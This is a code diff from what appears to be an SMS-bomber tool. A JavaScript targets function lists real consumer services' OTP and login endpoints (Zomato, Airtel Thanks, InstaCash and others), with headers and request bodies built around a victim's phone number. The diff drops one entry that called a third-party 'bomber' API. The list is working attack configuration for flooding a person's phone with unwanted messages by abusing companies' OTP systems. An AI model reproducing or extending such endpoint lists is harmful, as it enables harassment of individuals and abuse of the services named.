@@ -35,7 +35,6 @@ function targets(num) {
     a("Smytten","SMS","https://route.smytten.com/discover_user/NewDeviceDetails/addNewOtpCode","POST",F,J({phone:n,email:"test@example.com"})),
     a("Animall","SMS","https://animall.in/zap/auth/login","POST",F,J({phone:n,signupPlatform:"NATIVE_ANDROID"})),
     a("InstaCash","SMS","https://getinstacash.in/sell/getData.php","POST",{Host:"getinstacash.in",Accept:"*/*","X-Requested-With":"XMLHttpRequest","User-Agent":UA,"Content-Type":"application/x-www-form-urlencoded; charset=UTF-8",Origin:"https://getinstacash.in",Referer:"https://getinstacash.in/sell/login"},`type=sendOTP&mobile=${n}`),
-    a("FreeFire Bomber","SMS",`https://freefire-api.ct.ws/bomber4.php?phone=${n}&duration=10`,"GET",{"User-Agent":"Mozilla/5.0"}),
     a("KPN Fresh","SMS","https://api.kpnfresh.com/s/authn/api/v1/otp-generate?channel=WEB","POST",F,J({phone_number:{number:n,country_code:"+91"}})),
     a("Zomato","SMS","https://www.zomato.com/php/asyncLogin.php","POST",URLENC,`phone=${n}`),
     a("Airtel Thanks","SMS","https://www.airtel.in/thanks-app/otp","POST",F,J({mobile:n})),
